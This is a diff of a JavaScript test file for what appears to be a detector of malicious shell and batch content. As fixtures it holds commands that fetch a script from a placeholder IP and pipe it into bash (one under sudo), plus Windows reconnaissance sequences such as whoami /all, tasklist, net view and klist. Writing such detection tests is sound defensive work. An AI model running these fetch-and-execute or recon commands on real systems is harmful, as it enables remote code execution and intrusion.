@@ -612,3 +612,12 @@ test('Bash pipe-to-shell: an installer from the vendor\'s domain is worth a look
   assert.ok(fired('wget -qO- http://198.51.100.7/a | sudo bash', 'plaintext').has('Bash_Fetch_Pipe_Shell_IP_Host'));
   assert.ok(fired('bash <(curl -fsSL http://198.51.100.7/i.sh)', 'bash').has('Bash_Fetch_Pipe_Shell_IP_Host'));
 });
+
+test('Discovery_Cluster_Windows: recon commands, not identifiers that contain their names', () => {
+  // async.js: `taskList` (which holds "klist") and `location.hostname`.
+  const lib = 'function queue(worker){var taskList=[];taskList.push(t);if(!taskList.length)return;run(taskList);}\n'
+    + 'var h = location.hostname; const { hostname } = url;';
+  assert.ok(!fired(lib, 'js').has('Discovery_Cluster_Windows'));
+  assert.ok(fired('@echo off\nhostname\nwhoami /all\ntasklist /v > %TEMP%\\t.txt\nnet view\n', 'bat').has('Discovery_Cluster_Windows'));
+  assert.ok(fired('systeminfo & ipconfig /all & klist', 'bat').has('Discovery_Cluster_Windows'));
+});
